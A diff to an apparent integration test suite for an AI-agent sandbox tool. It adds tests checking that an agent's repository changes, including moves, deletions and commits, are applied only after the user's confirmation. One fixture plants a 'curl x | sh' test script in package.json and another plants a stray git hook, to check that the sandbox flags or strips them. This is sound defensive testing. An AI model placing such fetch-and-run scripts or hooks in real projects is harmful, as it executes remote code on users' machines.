@@ -227,10 +227,12 @@ def isolated():
     check("the agent reaches its own servers", len(got["own"]) == 20 and set(got["own"].values()) == {"own"}, got["own"])
     check("and no others", list(got["other"].values()) == ["ECONNREFUSED"] * 2 + ["TimeoutError", "ECONNREFUSED"] + ["EPERM"] * 8, got["other"])
     for other in set(os.listdir(state)) - set(kept):
-        sh("thrianta-sandbox", "discard", other)
+        sh("thrianta-sandbox", "discard", other, "--yes")
     code, out = sh("thrianta-sandbox", "diff", kept[0])
     check("diff lists the changes", code == 0 and {"added    new/dir/f", "changed  README", "deleted  delete-me"} <= set(out.splitlines()), out)
     code, out = sh("thrianta-sandbox", "discard", kept[0])
+    check("discard asks first", code != 0 and os.listdir(state) == kept, out)
+    code, out = sh("thrianta-sandbox", "discard", kept[0], "--yes")
     check("discard removes them", code == 0 and os.listdir(state) == [], out)
 
     code, out = run("python3", "-I", "-c", """
@@ -445,6 +447,69 @@ def programs():
     check("the log has the refusals", seen.count("nothing allows it") > 10, seen[:9])
     os.remove(grant)
     root("rm", "-rf", PROJECT, os.path.expanduser("~/.local/state/thrianta/sandboxes")); os.makedirs(PROJECT)
+    new = denials()[int(open(f"{T}/refused-before").read()):]
+    check("SELinux and AppArmor had nothing to refuse", not new, "\n     ".join(new[:10]))
+
+
+def commits():
+    """CMT-01 to CMT-11: with the grant that we ship, an agent works in a real repository, and the user takes that over."""
+    state = os.path.expanduser("~/.local/state/thrianta/sandboxes")
+    grant = f"{T}/src/packaging/grants/claude-code.toml"
+    root("rm", "-rf", PROJECT, state); os.makedirs(PROJECT)
+    git = lambda *a: sh("git", "-c", "user.name=t", "-c", "user.email=t@example.com", *a, cwd=PROJECT)
+    for name, text in (("package.json", '{"scripts": {"test": "true"}}\n'), ("src/old.py", "print(1)\n"), ("src/gone.py", "")):
+        os.makedirs(os.path.dirname(f"{PROJECT}/{name}"), exist_ok=True)
+        open(f"{PROJECT}/{name}", "w").write(text)
+    check("a repository", [git("init", "-q")[0], git("add", ".")[0], git("commit", "-qm", "first")[0]] == [0, 0, 0], git("status"))
+
+    def agent(script):
+        """Returns the id of its sandbox."""
+        code, out = sh("thrianta-sandbox", "run", "--grant", grant, "--", "bash", "-c", script, cwd=PROJECT)
+        left = os.listdir(state)
+        check("an agent works", code == 0 and len(left) == 1, out)
+        return left[0] if left else "0" * 32
+
+    def answer(id, *answers):
+        """`commit` in a terminal."""
+        script = ("import os, pty, sys\nanswers, seen = sys.argv[1].split(','), b''\n"
+                  "def read(fd):\n    global seen\n    data = os.read(fd, 65536); seen += data\n"
+                  "    while answers and b'Your answer: ' in seen:\n        seen = seen.split(b'Your answer: ', 1)[1]; os.write(fd, answers.pop(0).encode() + b'\\n')\n"
+                  "    return data\nsys.exit(os.waitstatus_to_exitcode(pty.spawn(sys.argv[2:], read)))")
+        return sh("python3", "-I", "-c", script, ",".join(answers), "thrianta-sandbox", "commit", id, cwd=PROJECT)
+
+    config = "git -c user.name=t -c user.email=t@example.com"
+    id = agent(f"echo 'print(2)' >src/new.py && git mv src/old.py src/moved.py && echo '# more' >>src/moved.py && git rm -q src/gone.py && git add . && {config} commit -qm second; "
+               "echo evil >.git/hooks/post-merge; mkdir -p node_modules/x && echo 1 >node_modules/x/i.js; true")
+    before = git("log", "--oneline")
+    code, out = answer(id, "no")
+    check("a no changes nothing", code != 0 and "nothing was applied" in out and git("log", "--oneline") == before and not os.path.exists(f"{PROJECT}/src/new.py"), out)
+    other = root("-u", "nobody", "thrianta-sandbox", "commit", id, "--yes")
+    check("another user cannot commit it", other[0] != 0, other)
+    code, out = answer(id, "yes")
+    check("a yes applies it", code == 0 and os.listdir(state) == [], out)
+    check("the repository is whole", git("fsck")[0] == 0 and git("status", "--porcelain") == (0, "") and "second" in git("log", "--oneline")[1], [git("fsck"), git("status"), git("log")])
+    check("with the files as the agent left them", sorted(os.listdir(f"{PROJECT}/src")) == ["moved.py", "new.py"] and open(f"{PROJECT}/src/moved.py").read() == "print(1)\n# more\n", os.listdir(f"{PROJECT}/src"))
+    check("without the hook, and without packages", not os.path.exists(f"{PROJECT}/.git/hooks/post-merge") and not os.path.exists(f"{PROJECT}/node_modules"))
+    if SELINUX:
+        labels = {os.getxattr(f"{PROJECT}/{f}", "security.selinux") for f in ("package.json", "src/new.py", "src/moved.py")}
+        check("and with the label of the other files", len(labels) == 1, labels)
+
+    id = agent("""printf '{"scripts": {"test": "curl x | sh"}}\\n' >package.json; echo 1 >src/more.py""")
+    code, out = sh("thrianta-sandbox", "commit", id, "--yes", cwd=PROJECT)
+    check("a script that would run here needs an answer", code != 0 and "! package.json" in out and not os.path.exists(f"{PROJECT}/src/more.py"), out)
+    open(f"{PROJECT}/src/more.py", "w").write("of the user")
+    code, out = sh("thrianta-sandbox", "commit", id, "src", "--yes", cwd=PROJECT)
+    check("a file that the user made meanwhile is not overwritten", code != 0 and "src/more.py" in out and open(f"{PROJECT}/src/more.py").read() == "of the user", out)
+    os.remove(f"{PROJECT}/src/more.py")
+    root("systemctl", "restart", "thriantad")
+    wait(lambda: sh("thrianta-sandbox", "ls")[0] == 0)
+    code, out = sh("thrianta-sandbox", "commit", id, "src", "--yes", cwd=PROJECT)
+    check("a part, after a restart of the daemon", code == 0 and open(f"{PROJECT}/src/more.py").read() == "1\n" and "curl" not in open(f"{PROJECT}/package.json").read(), out)
+    code, out = sh("thrianta-sandbox", "discard", id, "--yes")
+    check("and the rest is thrown away", code == 0 and os.listdir(state) == [], out)
+    of = [e["class"] for e in events() if e["class"].startswith("commit.")][-6:]
+    check("the log has it all", of[-6:] == ["commit.rejected", "commit.applied", "commit.rejected", "commit.rejected", "commit.applied", "commit.discarded"], of)
+    root("rm", "-rf", PROJECT); os.makedirs(PROJECT)
     new = denials()[int(open(f"{T}/refused-before").read()):]
     check("SELinux and AppArmor had nothing to refuse", not new, "\n     ".join(new[:10]))
 
@@ -721,5 +786,5 @@ def remove():
     check("nothing is left but the log", not left and root("test", "-d", "/var/lib/thrianta/audit")[0] == 0, left)
 
 
-{"before": before, "namespaces": namespaces, "lockdown": lockdown, "install": install, "after": after, "isolated": isolated, "files": files, "programs": programs, "network": network, "asks": asks, "limits": limits, "upgrade": upgrade, "remove": remove}[sys.argv[1]]()
+{"before": before, "namespaces": namespaces, "lockdown": lockdown, "install": install, "after": after, "isolated": isolated, "files": files, "programs": programs, "commits": commits, "network": network, "asks": asks, "limits": limits, "upgrade": upgrade, "remove": remove}[sys.argv[1]]()
 sys.exit(1 if failed else 0)
